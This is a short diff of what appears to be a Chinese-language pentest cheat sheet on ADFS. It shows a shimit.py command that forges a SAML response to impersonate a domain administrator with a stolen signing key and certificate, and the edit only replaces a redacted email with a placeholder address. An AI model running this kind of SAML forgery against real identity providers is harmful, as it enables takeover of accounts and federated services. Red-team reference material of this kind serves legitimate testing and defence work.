@@ -241,7 +241,7 @@ Get-MsolDomainFederationSettings -DomainName domain.com | select IssuerUri
 # 使用 shimit 伪造 SAML Response
 python shimit.py -idp http://adfs.domain.com/adfs/services/trust \
   -pk key.pem -c cert.pem \
-  -u domain\admin -n <EMAIL-REDACTED> \
+  -u domain\admin -n admin@domain.com \
   -r ADFS-admin -id 123456789012
 ```
 
